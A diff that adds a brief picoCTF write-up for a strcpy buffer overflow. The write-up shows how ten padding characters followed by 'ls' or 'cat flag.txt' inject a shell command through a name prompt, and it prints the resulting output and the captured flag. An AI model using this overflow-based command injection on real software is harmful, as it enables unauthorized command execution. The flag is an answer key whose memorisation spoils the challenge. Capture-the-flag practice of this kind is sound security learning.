@@ -1,0 +1,10 @@
+Exploit strcpy vulnerability
+Go past 10 characters, try AAAAAAAAAAls and you'll see flag.txt exists in local folder
+Repeat with cat flag.txt and that should do it
+
+
+What is your name?
+AAAAAAAAAAcat flag.txt
+Goodbye, AAAAAAAAAAcat flag.txt!
+picoCTF{0v3rfl0w_c0mm4nd_3185bc8f}
+
